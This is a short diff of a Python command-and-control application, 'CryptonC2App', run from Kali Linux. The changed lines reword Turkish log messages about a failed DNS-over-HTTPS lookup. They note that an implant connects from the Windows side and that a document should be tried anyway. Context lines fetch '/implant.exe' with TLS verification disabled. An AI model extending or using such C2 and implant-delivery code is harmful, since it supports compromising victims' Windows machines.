@@ -989,8 +989,10 @@ class CryptonC2App:
         try:
             ip = self._doh_resolve(host)
             if not ip:
-                self.log(f"⚠ DoH bile cozumlemedi — Kali'de internet yok "
-                         f"olabilir.")
+                self.log("ℹ DoH cozumleme basarisiz (Kali DNS/internet "
+                         "kisitli olabilir) — dokumani yine de deneyin: "
+                         "implant WINDOWS tarafindan baglanir, Kali DNS'i "
+                         "onemli degil.")
                 return
             self.log(f"ℹ {host} -> {ip} (DoH)")
             body = self._https_get(ip, host, "/implant.exe")
@@ -1002,7 +1004,9 @@ class CryptonC2App:
                          f"({len(body)} bayt)")
             return
         except Exception as e:
-            self.log(f"⚠ DoH yolu basarisiz: {e} — normal yolu deniyorum...")
+            self.log(f"ℹ DoH yolu basarisiz ({e}) — dokumani yine deneyin: "
+                     f"implant WINDOWS tarafindan baglanir, Kali DNS'i "
+                     f"onemli degil.")
         ctx = ssl.create_default_context()
         ctx.check_hostname = False
         ctx.verify_mode = ssl.CERT_NONE
